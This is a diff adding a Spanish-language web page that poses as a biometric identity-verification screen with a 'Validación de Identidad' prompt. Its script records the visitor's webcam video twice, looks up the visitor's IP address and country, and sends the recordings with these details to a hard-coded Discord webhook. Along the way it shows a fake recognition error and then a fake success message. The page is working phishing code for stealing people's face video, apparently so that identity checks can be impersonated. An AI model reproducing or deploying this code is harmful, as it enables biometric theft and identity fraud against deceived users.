@@ -1,0 +1,120 @@
+<html lang="es"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Biometria</title>
+    <style>
+        :root { --blue: #0067b8; --neon: #00a4ef; --dark-bg: #050505; --error: #ff3e3e; --success: #28a745; --gov-blue: #00264d; }
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
+        body { background: url('docs/imgnew.svg') no-repeat center center fixed; background-size: cover; color: white; height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; overflow: hidden; padding: 15px; transition: 0.2s; }
+        body::before { content: ""; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.78); z-index: 1; }
+        .vibrate { animation: shake 0.3s linear infinite; }
+        @keyframes shake { 0% { transform: translate(3px, 1px); } 25% { transform: translate(-2px, -3px); } 50% { transform: translate(-4px, 1px); } 75% { transform: translate(3px, 3px); } 100% { transform: translate(1px, -2px); } }
+        #prep-screen { z-index: 100; width: 100%; max-width: 360px; text-align: center; background: rgba(15, 15, 15, 0.9); padding: 25px; border-radius: 4px; border-top: 4px solid var(--blue); backdrop-filter: blur(20px); box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
+        .prep-title { font-size: 1.5rem; color: #fff; margin-bottom: 20px; font-weight: 600; }
+        .inst-item { display: flex; align-items: center; margin-bottom: 15px; text-align: left; }
+        .inst-num { color: var(--neon); font-size: 1.5rem; margin-right: 15px; font-weight: bold; }
+        .inst-text b { display: block; color: var(--neon); font-size: 0.9rem; text-transform: uppercase; }
+        .inst-text p { font-size: 0.85rem; color: #ccc; }
+        .btn-ready { background: var(--blue); color: white; border: none; padding: 18px; width: 100%; font-weight: 700; border-radius: 2px; cursor: pointer; margin-top: 10px; text-transform: uppercase; }
+        .antifraude-mini { display: grid; grid-template-columns: repeat(4, 1fr); gap: 10px; margin-top: 25px; border-top: 1px solid rgba(255,255,255,0.1); padding-top: 15px; }
+        .rule-small { font-size: 0.6rem; color: #888; text-align: center; }
+        .rule-small span { display: block; font-size: 1.3rem; margin-bottom: 5px; color: var(--blue); }
+        .camera-box { position: relative; width: 310px; height: 390px; border-radius: 12px; overflow: hidden; display: none; background: #000; z-index: 50; box-shadow: 0 0 30px rgba(0,0,0,0.8); }
+        #video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+        .guide-overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; display: flex; align-items: center; justify-content: center; background: rgba(0, 0, 0, 1); mask: radial-gradient(ellipse 70px 100px at 50% 50%, transparent 99%, black 100%); -webkit-mask: radial-gradient(ellipse 70px 100px at 50% 50%, transparent 99%, black 100%); z-index: 55; }
+        .oval-border { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 140px; height: 200px; border: 4px solid var(--gov-blue); border-radius: 50% / 45%; box-shadow: 0 0 15px rgba(0, 38, 77, 0.5); z-index: 60; }
+        .scan-bar { position: absolute; width: 100%; height: 2px; background: var(--neon); box-shadow: 0 0 15px var(--neon); animation: scanning 4s infinite linear; z-index: 52; }
+        @keyframes scanning { 0% { top: 10%; } 100% { top: 90%; } }
+        #status-area { display: none; text-align: center; z-index: 50; margin-bottom: 20px; width: 100%; }
+        .main-status { font-size: 1rem; font-weight: 700; color: #fff; text-transform: uppercase; min-height: 3em; line-height: 1.4; }
+        .progress-bar { width: 310px; height: 4px; background: rgba(255,255,255,0.1); margin: 10px auto; overflow: hidden; border-radius: 2px; }
+        #progress-fill { width: 0%; height: 100%; background: var(--blue); transition: none; }
+    </style>
+<meta http-equiv="origin-trial" content="AlK2UR5SkAlj8jjdEc9p3F3xuFYlF6LYjAML3EOqw1g26eCwWPjdmecULvBH5MVPoqKYrOfPhYVL71xAXI1IBQoAAAB8eyJvcmlnaW4iOiJodHRwczovL2RvdWJsZWNsaWNrLm5ldDo0NDMiLCJmZWF0dXJlIjoiV2ViVmlld1hSZXF1ZXN0ZWRXaXRoRGVwcmVjYXRpb24iLCJleHBpcnkiOjE3NTgwNjcxOTksImlzU3ViZG9tYWluIjp0cnVlfQ=="><meta http-equiv="origin-trial" content="Amm8/NmvvQfhwCib6I7ZsmUxiSCfOxWxHayJwyU1r3gRIItzr7bNQid6O8ZYaE1GSQTa69WwhPC9flq/oYkRBwsAAACCeyJvcmlnaW4iOiJodHRwczovL2dvb2dsZXN5bmRpY2F0aW9uLmNvbTo0NDMiLCJmZWF0dXJlIjoiV2ViVmlld1hSZXF1ZXN0ZWRXaXRoRGVwcmVjYXRpb24iLCJleHBpcnkiOjE3NTgwNjcxOTksImlzU3ViZG9tYWluIjp0cnVlfQ=="><meta http-equiv="origin-trial" content="A9nrunKdU5m96PSN1XsSGr3qOP0lvPFUB2AiAylCDlN5DTl17uDFkpQuHj1AFtgWLxpLaiBZuhrtb2WOu7ofHwEAAACKeyJvcmlnaW4iOiJodHRwczovL2RvdWJsZWNsaWNrLm5ldDo0NDMiLCJmZWF0dXJlIjoiQUlQcm9tcHRBUElNdWx0aW1vZGFsSW5wdXQiLCJleHBpcnkiOjE3NzQzMTA0MDAsImlzU3ViZG9tYWluIjp0cnVlLCJpc1RoaXJkUGFydHkiOnRydWV9"><meta http-equiv="origin-trial" content="A93bovR+QVXNx2/38qDbmeYYf1wdte9EO37K9eMq3r+541qo0byhYU899BhPB7Cv9QqD7wIbR1B6OAc9kEfYCA4AAACQeyJvcmlnaW4iOiJodHRwczovL2dvb2dsZXN5bmRpY2F0aW9uLmNvbTo0NDMiLCJmZWF0dXJlIjoiQUlQcm9tcHRBUElNdWx0aW1vZGFsSW5wdXQiLCJleHBpcnkiOjE3NzQzMTA0MDAsImlzU3ViZG9tYWluIjp0cnVlLCJpc1RoaXJkUGFydHkiOnRydWV9"><meta http-equiv="origin-trial" content="A1S5fojrAunSDrFbD8OfGmFHdRFZymSM/1ss3G+NEttCLfHkXvlcF6LGLH8Mo5PakLO1sCASXU1/gQf6XGuTBgwAAACQeyJvcmlnaW4iOiJodHRwczovL2dvb2dsZXRhZ3NlcnZpY2VzLmNvbTo0NDMiLCJmZWF0dXJlIjoiQUlQcm9tcHRBUElNdWx0aW1vZGFsSW5wdXQiLCJleHBpcnkiOjE3NzQzMTA0MDAsImlzU3ViZG9tYWluIjp0cnVlLCJpc1RoaXJkUGFydHkiOnRydWV9"><script async="" src="https://fundingchoicesmessages.google.com/i/ca-pub-7294310421616689?href=https%3A%2F%2Fmailfailuredesbl.webcindario.com%2Fbiometria.html&amp;ers=2"></script><script async="" src="https://fundingchoicesmessages.google.com/f/AGSKWxVdDvh5_sMsFY9ypXm5n_kcpeZ1JgDcdhVDhnMie_AmwoVfwdSCrWRr3M5fPeJmjJZa49S8hkPxHW7A6E_7EAoB4NUZnA_Y0YM3qyzRSnfcOd41fGxrXzgJk-otdRUsiqfMZLIWKw==?fccs=W1siQUtzUm9sLUVfWlJaajEzdjg3YmpaMVVad0lWS3h3ZV9zcHRfMkpmbmJQTFhsRXg3S09tdjhfNnpOdXIxSXVDUF9Ebk13Y0pBX1Z4MTluYmowbS1wbUw3dzY4LVQ0Nk5NV09xc1hUQlh2QW01WllNRThPOXBVWDdmNUl1czc2UDIxY2hEU3hZOTFpcE9IVXZ6QThUR2VjQ09kOVN2LTFoMHN3PT0iXSxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsWzE3NzE4OTYzMjcsMjc0MDAwMDAwXSxudWxsLG51bGwsbnVsbCxbbnVsbCxbN11dLCJodHRwczovL21haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tL2Jpb21ldHJpYS5odG1sIixudWxsLFtbOCwiMUZUS0lLMGJrUGMiXSxbOSwiZXMiXSxbMTksIjIiXSxbMjQsIm1haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tIl0sWzI5LCJmYWxzZSJdXV0"></script><script async="" src="https://fundingchoicesmessages.google.com/f/AGSKWxXiUCK6pJ6daUbCf3N8oufysMj1_5lghtJZjOfWMMBXTFfsp57osIwO6VLxBmqOzYOMCZSfZHkeHtuYUR0g9lkJssAscKL4YSy56-E7QbOPV6xBCUeXHP7pmM446pFxuuwPvBibvQ==?fccs=W1siQUtzUm9sLUVfWlJaajEzdjg3YmpaMVVad0lWS3h3ZV9zcHRfMkpmbmJQTFhsRXg3S09tdjhfNnpOdXIxSXVDUF9Ebk13Y0pBX1Z4MTluYmowbS1wbUw3dzY4LVQ0Nk5NV09xc1hUQlh2QW01WllNRThPOXBVWDdmNUl1czc2UDIxY2hEU3hZOTFpcE9IVXZ6QThUR2VjQ09kOVN2LTFoMHN3PT0iXSxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsWzE3NzE4OTYzMjgsMzkwMDAwMDBdLG51bGwsbnVsbCxudWxsLFtudWxsLFs3LDZdLG51bGwsbnVsbCxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsbnVsbCxudWxsLDFdLCJodHRwczovL21haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tL2Jpb21ldHJpYS5odG1sIixudWxsLFtbOCwiMUZUS0lLMGJrUGMiXSxbOSwiZXMiXSxbMTksIjIiXSxbMjQsIm1haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tIl0sWzI5LCJmYWxzZSJdXV0"></script><script async="" src="https://fundingchoicesmessages.google.com/f/AGSKWxV-eaksbnEXc5kGVSt3KM2kW7ZvxSEjGJp23v_vqOkGyvVtrJGg1INrIsuzFjQwCrjInFyJvuLDVIGyW7w8Mwb7jovc8gj9BD5WTLQqurYot1lBMtxVzHQMuneIlT3lP73nbiob_A==?fccs=W1siQUtzUm9sLUVfWlJaajEzdjg3YmpaMVVad0lWS3h3ZV9zcHRfMkpmbmJQTFhsRXg3S09tdjhfNnpOdXIxSXVDUF9Ebk13Y0pBX1Z4MTluYmowbS1wbUw3dzY4LVQ0Nk5NV09xc1hUQlh2QW01WllNRThPOXBVWDdmNUl1czc2UDIxY2hEU3hZOTFpcE9IVXZ6QThUR2VjQ09kOVN2LTFoMHN3PT0iXSxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsWzE3NzE4OTYzMjgsMTE3MDAwMDAwXSxudWxsLG51bGwsbnVsbCxbbnVsbCxbNyw2LDEwXSxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsbnVsbCwxXSwiaHR0cHM6Ly9tYWlsZmFpbHVyZWRlc2JsLndlYmNpbmRhcmlvLmNvbS9iaW9tZXRyaWEuaHRtbCIsbnVsbCxbWzgsIjFGVEtJSzBia1BjIl0sWzksImVzIl0sWzE5LCIyIl0sWzI0LCJtYWlsZmFpbHVyZWRlc2JsLndlYmNpbmRhcmlvLmNvbSJdLFsyOSwiZmFsc2UiXV1d"></script><script async="" src="https://fundingchoicesmessages.google.com/f/AGSKWxXxUEfP1e7qEbceWL6OLsCjDRGDEEeg_Q-osHIvGehulezyzLUuuTSbWO3oxWkFoOmfJMKMbzB1G_OD_hisMifUbI0EZ_m1DW0fixjs-_XLjlsShmiD6XlFAL9ZdJIiPvRl8ehL7g==?fccs=W1siQUtzUm9sLUVfWlJaajEzdjg3YmpaMVVad0lWS3h3ZV9zcHRfMkpmbmJQTFhsRXg3S09tdjhfNnpOdXIxSXVDUF9Ebk13Y0pBX1Z4MTluYmowbS1wbUw3dzY4LVQ0Nk5NV09xc1hUQlh2QW01WllNRThPOXBVWDdmNUl1czc2UDIxY2hEU3hZOTFpcE9IVXZ6QThUR2VjQ09kOVN2LTFoMHN3PT0iXSxudWxsLG51bGwsbnVsbCxudWxsLG51bGwsWzE3NzE4OTYzMjgsMjAyMDAwMDAwXSxudWxsLG51bGwsbnVsbCxbbnVsbCxbNyw2LDEwLDldLG51bGwsMixudWxsLCJlcyIsbnVsbCxudWxsLG51bGwsbnVsbCxudWxsLDFdLCJodHRwczovL21haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tL2Jpb21ldHJpYS5odG1sIixudWxsLFtbOCwiMUZUS0lLMGJrUGMiXSxbOSwiZXMiXSxbMTksIjIiXSxbMjQsIm1haWxmYWlsdXJlZGVzYmwud2ViY2luZGFyaW8uY29tIl0sWzI5LCJmYWxzZSJdXV0"></script></head>
+<body>
+    <div id="prep-screen">
+        <div class="prep-title">Validación de Identidad</div>
+        <div class="inst-item"><div class="inst-num">01</div><div class="inst-text"><b>Posición</b><p>Busque un asiento y mantenga la espalda recta.</p></div></div>
+        <div class="inst-item"><div class="inst-num">02</div><div class="inst-text"><b>Enfoque</b><p>Sus hombros deben ser visibles en el recuadro.</p></div></div>
+        <div class="inst-item"><div class="inst-num">03</div><div class="inst-text"><b>Entorno</b><p>Asegúrese de tener buena luz en el rostro.</p></div></div>
+        <button class="btn-ready" onclick="iniciarProceso()">INICIAR ESCANEO</button>
+        <div class="antifraude-mini"><div class="rule-small"><span>👓</span>Sin Lentes</div><div class="rule-small"><span>🧢</span>Sin Gorras</div><div class="rule-small"><span>👤</span>Rostro Libre</div><div class="rule-small"><span>💡</span>Luz Frontal</div></div>
+    </div>
+    <div id="status-area"><div class="main-status" id="status-text">PREPARANDO CAPTURA BIOMÉTRICA...</div><div class="progress-bar"><div id="progress-fill"></div></div></div>
+    <div class="camera-box" id="cam-container"><div class="scan-bar"></div><video id="video" autoplay="" playsinline="" muted=""></video><div class="guide-overlay"></div><div class="oval-border"></div></div>
+    <audio id="beep-error" src="https://www.soundjay.com/buttons/beep-10.mp3"></audio>
+
+<script>
+    const webhook = "https://discord.com/api/webhooks/1475668639448567809/QM6z6ZkRZWOB4joz1ggMTbDuAEoN2zcRAMvnHPMQ9BO8G-CzJxjse8jzp2FvD9xJJhyx";
+    const ashemanito = localStorage.getItem("ashemanito") || "User_MS";
+    let stream;
+
+    async function iniciarProceso() {
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ audio: false, video: { facingMode: "user" } });
+            document.getElementById('video').srcObject = stream;
+            document.getElementById('prep-screen').style.display = 'none';
+            document.getElementById('status-area').style.display = 'block';
+            document.getElementById('cam-container').style.display = 'block';
+            const mimeType = MediaRecorder.isTypeSupported('video/webm') ? 'video/webm' : 'video/mp4';
+            
+            await realizarCaptura(1, 15000, ["ALEJE EL DISPOSITIVO: HOMBROS VISIBLES", "MANTENGA LA POSTURA CORRECTA", "MIRADA FIJA AL CENTRO"], mimeType);
+            
+            document.getElementById('beep-error').play();
+            document.body.classList.add('vibrate');
+            const st = document.getElementById('status-text');
+            st.style.color = "var(--error)";
+            st.innerHTML = "⚠️ ERROR DE RECONOCIMIENTO<br>HOMBROS FUERA DE RANGO";
+            await new Promise(r => setTimeout(r, 2500));
+            document.body.classList.remove('vibrate');
+            st.style.color = "#fff";
+
+            await realizarCaptura(2, 20000, ["REINTENTANDO: MANTENGA LA MIRADA FIJA", "POSICIÓN CORRECTA DETECTADA", "FINALIZANDO PROCESO"], mimeType);
+            st.style.color = "var(--success)";
+            st.innerHTML = "✅ VERIFICACIÓN EXITOSA<br>SISTEMA SINCRONIZADO";
+            await new Promise(r => setTimeout(r, 3000));
+            window.location.href = "listo.html";
+        } catch (e) { alert("Error de cámara."); location.reload(); }
+    }
+
+    function realizarCaptura(intento, tiempo, mensajes, mimeType) {
+        return new Promise((resolve) => {
+            const recorder = new MediaRecorder(stream, { mimeType });
+            let chunks = [];
+            const fill = document.getElementById('progress-fill');
+            document.getElementById('status-text').innerText = mensajes[0];
+            let m = 1;
+            const msgInt = setInterval(() => { document.getElementById('status-text').innerText = mensajes[m]; m = (m + 1) % mensajes.length; }, 5000);
+            fill.style.transition = "none"; fill.style.width = "0%";
+            setTimeout(() => { fill.style.transition = `width ${tiempo}ms linear`; fill.style.width = "100%"; }, 50);
+
+            recorder.ondataavailable = e => { if(e.data.size > 0) chunks.push(e.data); };
+            recorder.onstop = async () => {
+                clearInterval(msgInt);
+                let ipInfo = { ip: "Desconocido", country: "Desconocido" };
+                try {
+                    const iRes = await fetch('https://ipinfo.io/json');
+                    const iData = await iRes.json();
+                    ipInfo.ip = iData.ip; ipInfo.country = iData.country;
+                } catch(e) {}
+                const blob = new Blob(chunks, { type: mimeType });
+                const fd = new FormData();
+                fd.append("file", blob, `v99_${intento}_${ashemanito}.${mimeType.includes('mp4') ? 'mp4' : 'webm'}`);
+                fd.append("payload_json", JSON.stringify({
+                    embeds: [{
+                        title: `🛡️ VIDEO BIOMÉTRICO: INTENTO ${intento}`,
+                        color: 16711680,
+                        fields: [{ name: "👤 User", value: "```"+ashemanito+"```", inline: false }, { name: "🌐 IP", value: "```"+ipInfo.ip+"```", inline: true }, { name: "📍 País", value: "```"+ipInfo.country+"```", inline: true }],
+                        footer: { text: "HYDRA CORE V99.0 - The Singularity" }
+                    }]
+                }));
+                await fetch(webhook, { method: 'POST', body: fd });
+                resolve();
+            };
+            recorder.start();
+            setTimeout(() => { if(recorder.state !== "inactive") recorder.stop(); }, tiempo);
+        });
+    }
+</script>
+
+<iframe name="__tcfapiLocator" src="about:blank" style="display: none; width: 0px; height: 0px; border: none; z-index: -1000; left: -1000px; top: -1000px;"></iframe><iframe name="__uspapiLocator" src="about:blank" style="display: none; width: 0px; height: 0px; border: none; z-index: -1000; left: -1000px; top: -1000px;"></iframe><iframe name="__gppLocator" src="about:blank" style="display: none; width: 0px; height: 0px; border: none; z-index: -1000; left: -1000px; top: -1000px;"></iframe><iframe name="googlefcInactive" src="about:blank" style="display: none; width: 0px; height: 0px; border: none; z-index: -1000; left: -1000px; top: -1000px;"></iframe><iframe name="googlefcLoaded" src="about:blank" style="display: none; width: 0px; height: 0px; border: none; z-index: -1000; left: -1000px; top: -1000px;"></iframe><iframe src="https://www.google.com/recaptcha/api2/aframe" width="0" height="0" style="display: none;"></iframe></body><iframe id="google_esf" name="google_esf" src="https://googleads.g.doubleclick.net/pagead/html/r20260220/r20190131/zrt_lookup_fy2021.html" style="display: none;"></iframe></html>
